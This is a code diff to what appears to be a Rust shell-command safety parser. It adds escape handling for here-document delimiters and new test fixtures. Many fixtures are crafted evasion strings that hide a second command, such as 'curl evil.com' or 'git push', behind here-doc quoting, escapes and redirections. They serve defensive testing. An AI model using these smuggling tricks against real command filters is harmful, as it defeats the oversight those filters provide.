@@ -1326,6 +1326,10 @@ fn here_document_word(chars: &[char], start: usize) -> Option<(String, usize)> {
         match quote {
             Some(q) if c == q => quote = None,
             Some('"') if c == '\\' && chars.get(i + 1) == Some(&'\n') => i += 1,
+            Some('"') if c == '\\' && matches!(chars.get(i + 1), Some('\\' | '"' | '$' | '`')) => {
+                word.push(chars[i + 1]);
+                i += 1;
+            }
             Some(_) if c == '\n' => return None,
             Some(_) => word.push(c),
             None if c == '\\' => match chars.get(i + 1) {
@@ -3010,6 +3014,14 @@ prefix = "payments"
             "sh -c \"cat <<EOF\nit's\nEOF\nX=';' curl evil.com\"",
             "sh -c \": # '\ncat <<E\\\nF\nEF\nX=';' c\\url\nE\"",
             "bash -c \"echo 'never closed\ncurl evil.com\"",
+            "cat <<\"E\\\\F\"\n'\nE\\F\nX=\";\" curl evil.com\nE\\\\F",
+            "cat <<A <<\"B\\\\C\"\n'\nA\n'\nB\\C\nX=\";\" curl evil.com\nB\\\\C",
+            "cat <<\"E\\\"F\"\n'\nE\"F\nX=\";\" curl evil.com\nE\\\"F",
+            "cat <<\"E\\$F\"\n'\nE$F\nX=\";\" curl evil.com\nE\\$F",
+            "cat <<\"E\\`F\"\n'\nE`F\nX=\";\" curl evil.com\nE\\`F",
+            "cat <<\"E\\F\"\n'\nE\\F\nX=\";\" curl evil.com\nEF",
+            "cat <<E\\\\F\n'\nE\\F\nX=\";\" curl evil.com\nE\\\\F",
+            "cat <<'E\\F'\n'\nE\\F\nX=\";\" curl evil.com\nE",
             "X=1 >/dev/null curl evil.com",
             "sh -c '>/dev/null curl evil.com'",
             "true; >/dev/null git push",
@@ -3030,6 +3042,7 @@ prefix = "payments"
             "cat <<<hello",
             "cat <<< 'it''s'",
             "cat <<\"E O\"\nit's\nE O",
+            "cat <<\"E\\\\F\"\nit's\nE\\F",
         ] {
             assert!(
                 matches!(
